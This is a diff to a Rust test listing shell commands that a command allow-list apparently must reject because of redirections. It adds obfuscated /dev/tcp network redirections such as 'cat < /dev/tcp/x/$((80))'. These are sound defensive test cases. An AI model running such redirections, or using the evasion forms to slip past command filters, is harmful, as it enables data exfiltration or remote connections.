@@ -347,6 +347,8 @@ fn a_redirection_takes_a_command_off_the_list_unless_it_goes_nowhere() {
         "ls > \"$X\"",
         "ls > /dev/tcp/x/80",
         "cat < /dev/tcp/x/80",
+        "cat < /dev/tcp/x/$((80))",
+        "cat < \"/dev/$X\"",
         "cat < \"$X\"",
         "{ ls; } > a",
         "( ls ) > a",
